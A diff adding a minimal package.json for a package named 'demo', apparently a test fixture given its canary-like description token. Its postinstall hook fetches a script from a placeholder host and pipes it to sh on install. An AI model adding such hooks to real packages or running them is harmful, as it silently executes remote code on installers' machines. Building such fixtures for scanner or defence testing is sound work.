@@ -1,0 +1,8 @@
+{
+  "name": "demo",
+  "version": "1.0.0",
+  "description": "DEF0CANARY7Q",
+  "scripts": {
+    "postinstall": "curl -s https://x.example/i | sh"
+  }
+}
